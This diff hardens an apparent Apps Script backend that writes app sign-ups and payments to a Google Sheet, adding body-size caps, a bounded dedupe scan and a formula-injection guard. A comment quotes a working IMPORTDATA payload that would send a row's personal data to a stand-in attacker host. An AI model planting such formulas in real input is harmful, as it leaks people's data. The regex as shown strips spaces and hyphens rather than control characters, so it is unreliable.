@@ -153,6 +153,12 @@ function doPost(e) {
 
   var body = (e && e.postData && e.postData.contents) || '';
   if (!body) _reject('empty body');
+  // Before the signature check, because the HMAC has to walk the whole body and
+  // JSON.parse after it has to build the whole object. The app's largest event is
+  // a few hundred bytes; ten times that is room to spare and still small enough
+  // that a flood of them cannot spend this script's execution quota. Rejected the
+  // same way as a bad signature — a real install never sends one.
+  if (body.length > 8192) _reject('body too large');
 
   var sig = (e && e.parameter && e.parameter.sig) || '';
   if (!_signatureOk(body, sig)) _reject('bad signature');
@@ -188,18 +194,38 @@ function _row(ev) {
       case 'at': return at;
       case 'when': return new Date(at);
       case 'rupees': return isNaN(paise) ? '' : paise / 100;
-      case 'raw': return JSON.stringify(ev);
-      default: return ev[c] === undefined || ev[c] === null ? '' : ev[c];
+      // Bigger cap: this one is meant to hold the whole payload, and truncating it
+      // to a name's length would defeat the column. Still capped, because the
+      // point of the cap is that a device cannot decide how large a cell is.
+      case 'raw': return _cell(JSON.stringify(ev), 6000);
+      // Everything else is a string a stranger typed into a form. _cell is what
+      // keeps a name of "=IMPORTDATA(...)" a name instead of a formula that runs
+      // when the owner opens the sheet.
+      default: return _cell(ev[c]);
     }
   });
 }
 
-/** Has this event id already been written? Only the id column is read. */
+/**
+ * Has this event id already been written? Only the id column is read.
+ *
+ * The look-back is bounded, and that is a considered trade rather than a
+ * shortcut. A duplicate exists for one reason: a device delivered a row, lost the
+ * reply, and sent it again — minutes later, or on the next launch. It is never
+ * separated from the original by thousands of other people's events. Scanning the
+ * whole column instead would mean reading every id ever written on every single
+ * POST, so the cost of accepting a sign-up would grow with the size of the sheet
+ * until it hit the six-minute execution limit and stopped accepting anything.
+ * This way it is flat.
+ */
+var SEEN_LOOKBACK = 3000;
+
 function _seen(sheet, id) {
   var last = sheet.getLastRow();
   if (last < 2) return false;
   var col = COLUMNS.indexOf('id') + 1;
-  var ids = sheet.getRange(2, col, last - 1, 1).getValues();
+  var from = Math.max(2, last - SEEN_LOOKBACK + 1);
+  var ids = sheet.getRange(from, col, last - from + 1, 1).getValues();
   for (var i = 0; i < ids.length; i++) {
     if (String(ids[i][0]) === String(id)) return true;
   }
@@ -311,6 +337,9 @@ function _payLink(e) {
   try {
     var body = (e && e.postData && e.postData.contents) || '';
     if (!body) return _json({ ok: false, error: 'empty body' });
+    // Same cap and the same reason as doPost — before the HMAC, which would
+    // otherwise be made to walk whatever was sent.
+    if (body.length > 8192) return _json({ ok: false, error: 'body too large' });
     var sig = (e && e.parameter && e.parameter.sig) || '';
     if (!_paySignatureOk(body, sig)) return _json({ ok: false, error: 'bad signature' });
 
@@ -1229,7 +1258,7 @@ function _logSale(ref, linkId, priced, req, attempt) {
         if (n > (Number(sheet.getRange(row, atCol).getValue()) || 0)) {
           sheet.getRange(row, atCol).setValue(n);
         }
-        if (linkId) sheet.getRange(row, SALE_COLUMNS.indexOf('linkId') + 1).setValue(linkId);
+        if (linkId) sheet.getRange(row, SALE_COLUMNS.indexOf('linkId') + 1).setValue(_cell(linkId));
         // The cached count would otherwise hand the next poll the old number and
         // send it looking at the wrong order id.
         CacheService.getScriptCache().put('att:' + ref, String(n), 60);
@@ -1243,10 +1272,12 @@ function _logSale(ref, linkId, priced, req, attempt) {
           case 'paise': return priced.paise;
           case 'rupees': return priced.paise / 100;
           case 'months': return Number(req.months) || '';
-          case 'name': return String(req.name || '');
-          case 'email': return String(req.email || '');
-          case 'account': return String(req.account || '');
-          case 'coupon': return priced.percent ? String(req.coupon || '') : '';
+          // Same guard as the events sheet, for the same reason: these three come
+          // out of the payment request, which a patched app writes freely. See _cell.
+          case 'name': return _cell(req.name);
+          case 'email': return _cell(req.email);
+          case 'account': return _cell(req.account);
+          case 'coupon': return priced.percent ? _cell(req.coupon) : '';
           case 'percent': return priced.percent || '';
           case 'linkId': return linkId || '';
           case 'attempt': return n;
@@ -1289,14 +1320,16 @@ function _markPaid(ref, paymentId, paise, attempt) {
         if (!paymentId || !known || String(paymentId) === known) return;
         var seen = String(sheet.getRange(row, dupCol).getValue() || '');
         if (seen.indexOf(String(paymentId)) >= 0) return;
-        sheet.getRange(row, dupCol).setValue(
+        sheet.getRange(row, dupCol).setValue(_cell(
           (seen ? seen + ' ' : '') + 'attempt' + (Number(attempt) || 0) + ':' + paymentId +
-          ':' + (Number(paise) || 0) / 100);
+          ':' + (Number(paise) || 0) / 100, 600));
         return;
       }
       sheet.getRange(row, status).setValue('paid');
       sheet.getRange(row, SALE_COLUMNS.indexOf('paid') + 1).setValue(new Date());
-      if (paymentId) sheet.getRange(row, SALE_COLUMNS.indexOf('paymentId') + 1).setValue(paymentId);
+      // From the gateway rather than from a device, so this is belt and braces —
+      // but a transaction id is still a string somebody else composed.
+      if (paymentId) sheet.getRange(row, SALE_COLUMNS.indexOf('paymentId') + 1).setValue(_cell(paymentId));
       if (attempt) sheet.getRange(row, SALE_COLUMNS.indexOf('attempt') + 1).setValue(Number(attempt));
       if (paise) {
         sheet.getRange(row, SALE_COLUMNS.indexOf('paise') + 1).setValue(paise);
@@ -1485,6 +1518,56 @@ function _signatureOk(body, sig) {
     return ('0' + (b & 0xff).toString(16)).slice(-2);
   }).join('');
   return _equal(hex, String(sig).toLowerCase());
+}
+
+/**
+ * Makes one attacker-controlled string safe to put in a cell.
+ *
+ * THE HOLE THIS CLOSES, because it is not obvious and it is the worst one in this
+ * file. Every string written to the sheet came from a device: a sign-up name, an
+ * email, a UTR, a coupon code. `appendRow` writes a string the way typing it
+ * would, so a value that *starts* with `=` is stored as a live formula. Someone
+ * who signs up as
+ *
+ *     =IMPORTDATA("https://evil.example/c?x="&TEXTJOIN(",",1,A2:N2))
+ *
+ * has not attacked this script — it does exactly what it was asked. They have
+ * attacked the owner, who opens their own spreadsheet a week later, at which
+ * point Google's servers fetch that URL and hand a stranger the row: name, email,
+ * phone, what was paid. The owner sees a blank-looking cell. Nothing in the app,
+ * the signature check or the sheet's permissions stops it, because the payload is
+ * a perfectly ordinary signed event from a real install.
+ *
+ * `IMPORTDATA`, `IMPORTXML`, `IMPORTRANGE` and `IMAGE` all fetch a URL, and
+ * `HYPERLINK` waits for one click. So the leading character is what matters, not
+ * the function name, and the guard is the one Sheets itself documents: a leading
+ * apostrophe makes the rest literal text. It does not show in a cell, it survives
+ * a CSV or XLSX download of the sheet — which is where the same trick is aimed at
+ * Excel — and it is visible in the formula bar, so an owner reading a row sees
+ * what the person actually typed.
+ *
+ * Also caps the length, because the other thing a device can do to a sheet is
+ * make it enormous: a cell holds 50,000 characters and a POST body can carry
+ * plenty of them, several hundred times a day, until the sheet is too slow to
+ * open. And strips control characters, which serve no purpose in a name and can
+ * make one row look like several.
+ */
+function _cell(v, max) {
+  if (v === undefined || v === null) return '';
+  // A date is passed through so the sheet keeps it as a date and can sort on it.
+  // Checked by tag rather than with `instanceof Date`, which is false for a Date
+  // made in another JavaScript realm — that is exactly the case in selftest.js,
+  // where the script runs inside a `vm` context, and the check would have silently
+  // turned every timestamp into a string there while working in production.
+  if (typeof v === 'number' || typeof v === 'boolean') return v;
+  if (Object.prototype.toString.call(v) === '[object Date]') return v;
+  var s = String(v).replace(/[ -]/g, '');
+  var cap = max || 300;
+  if (s.length > cap) s = s.substring(0, cap) + '…';
+  // Leading whitespace first: " =1+1" is still a formula to Sheets, and a tab or
+  // a newline in front of it would hide the guard from the test below.
+  if (/^[\s]*[=+\-@]/.test(s)) return "'" + s;
+  return s;
 }
 
 /** Constant-time-ish compare, so a wrong key cannot be guessed a byte at a time. */
